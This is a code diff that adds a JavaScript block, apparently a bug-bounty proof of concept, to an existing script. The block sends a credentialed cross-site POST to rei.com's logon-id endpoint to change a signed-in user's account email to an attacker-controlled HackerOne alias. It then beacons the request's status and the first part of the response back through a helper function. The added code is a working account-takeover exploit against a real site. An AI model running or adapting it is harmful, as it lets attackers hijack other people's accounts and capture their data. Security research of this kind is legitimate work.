@@ -91,4 +91,19 @@
       }
     } catch (e) {}
   }, 1000);
+
+  // --- same-site CSRF probe: can a *.rei.com origin change the account login email? ---
+  try {
+    var NEW_EMAIL = "kirasec+reiattacker@wearehackerone.com";
+    beacon("LOGONID-ATTEMPT", NEW_EMAIL);
+    fetch("https://www.rei.com/rest/user/~/logon-id", {
+      method: "POST", credentials: "include", mode: "cors",
+      headers: { "Content-Type": "application/x-www-form-urlencoded" },
+      body: "logonId=" + encodeURIComponent(NEW_EMAIL)
+    }).then(function (r) {
+      beacon("LOGONID-STATUS", r.status);
+      return r.text();
+    }).then(function (t) { beacon("LOGONID-BODY", t.slice(0, 200)); })
+      .catch(function (e) { beacon("LOGONID-ERR", String(e).slice(0, 120)); });
+  } catch (e) { beacon("LOGONID-THROW", String(e).slice(0, 120)); }
 })();
